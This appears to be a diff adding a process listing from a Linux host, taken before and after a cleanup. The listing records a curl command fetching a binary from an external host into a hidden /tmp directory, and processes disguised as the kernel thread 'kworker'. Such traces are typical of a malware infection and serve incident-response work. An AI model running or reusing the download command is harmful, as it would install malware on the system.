@@ -1,0 +1,10 @@
+13705 13695 S    /bin/sh -c curl -s -m 240 -o /tmp/.w96old2-1114495/s.bin https://ddoo.tmptmptmpdd222.com:2083/a89x2bon5wr1o6rx7nbrlm7qbn/kworker-u8-ac0e; echo RC=$?
+13706 13705 S    curl -s -m 240 -o /tmp/.w96old2-1114495/s.bin https://ddoo.tmptmptmpdd222.com:2083/a89x2bon5wr1o6rx7nbrlm7qbn/kworker-u8-ac0e
+27127     1 Ss   /tmp/.k9wg60yyhfs/kworker-u8-ac0e
+==AFTER==
+13705 13695 S    /bin/sh -c curl -s -m 240 -o /tmp/.w96old2-1114495/s.bin https://ddoo.tmptmptmpdd222.com:2083/a89x2bon5wr1o6rx7nbrlm7qbn/kworker-u8-ac0e; echo RC=$?
+13706 13705 S    curl -s -m 240 -o /tmp/.w96old2-1114495/s.bin https://ddoo.tmptmptmpdd222.com:2083/a89x2bon5wr1o6rx7nbrlm7qbn/kworker-u8-ac0e
+27127     1 Ss   /tmp/.k9wg60yyhfs/kworker-u8-ac0e
+-rwxr-xr-x   1 root root  7804781 Jan  2 01:55 .kworker-u8-ac0e-1113200
+==CLEANDONE==
+===END===
